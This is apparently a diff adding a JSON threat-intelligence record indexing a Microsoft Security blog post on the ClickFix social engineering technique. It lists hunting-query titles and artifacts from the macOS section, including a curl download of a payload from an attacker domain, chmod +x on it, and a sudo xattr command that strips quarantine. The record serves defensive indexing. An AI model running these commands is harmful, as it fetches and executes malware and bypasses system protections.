@@ -1,0 +1,71 @@
+{
+ "id": "2025-08-21-microsoft-think-before-you-clickfix-analyzing-the-clickfix-social",
+ "source": "microsoft",
+ "sourceName": "Microsoft Security",
+ "title": "Think before you Click(Fix): Analyzing the ClickFix social engineering technique",
+ "url": "https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique/",
+ "published": "2025-08-21",
+ "summary": "The ClickFix social engineering technique has been growing in popularity, with campaigns targeting thousands of enterprise and end-user devices daily. This technique exploits users’ tendency to resolve technical issues by tricking them into running malicious commands. These commands, in turn, deliver payloads that ultimately lead to information theft and exfiltration.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "KQL",
+   "title": "Identify ClickFix commands execution",
+   "tables": [
+    "DeviceRegistryEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "Lampion malware activity",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "IP list and domain list- _Im_NetworkSession",
+   "tables": []
+  },
+  {
+   "language": "KQL",
+   "title": "IP list - _Im_WebSession",
+   "tables": []
+  },
+  {
+   "language": "KQL",
+   "title": "file hash list - imFileEvent",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/.pass",
+   "section": "Beyond Windows: ClickFix targeting macOS users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -o /tmp/update https://applemacios.com/getrur/update",
+   "program": "curl",
+   "section": "Beyond Windows: ClickFix targeting macOS users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo -S xattr -c",
+   "program": "sudo",
+   "section": "Beyond Windows: ClickFix targeting macOS users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chmod +x /tmp/update",
+   "program": "chmod",
+   "section": "Beyond Windows: ClickFix targeting macOS users"
+  }
+ ]
+}
